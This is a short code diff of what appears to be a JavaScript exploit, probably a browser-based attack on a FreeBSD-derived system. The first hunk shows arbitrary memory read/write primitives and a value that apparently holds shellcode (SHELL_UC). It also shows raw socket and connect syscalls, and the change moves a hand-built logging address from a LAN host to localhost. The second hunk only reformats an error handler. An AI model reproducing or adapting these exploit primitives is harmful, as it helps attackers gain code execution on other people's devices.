@@ -922,8 +922,8 @@ function run(){
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x07); RW.write8(SADDR+3n,0xc8);
-                  RW.write8(SADDR+4n,192); RW.write8(SADDR+5n,168); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,111);
+                  RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x00); RW.write8(SADDR+3n,0x01);
+                  RW.write8(SADDR+4n,127); RW.write8(SADDR+5n,0); RW.write8(SADDR+6n,0); RW.write8(SADDR+7n,1);
                   doSys(97,2n,1n,0n,0n,0n,pg398++);
                   logFd=RW.read64(SCR);
                   doSys(98,logFd,SADDR,16n,0n,0n,pg398++);
@@ -1776,6 +1776,8 @@ setTimeout(__go,1200);
     });
   }
   window.addEventListener("error", function (e) {
-    addLine("JS-ERR  " + (e && e.message ? e.message : "error"), "bad");
-  });
+    addLine("JS-ERR  " + (e && e.message ? e.message : "error"), "bad");
+
+  });
+
 })();
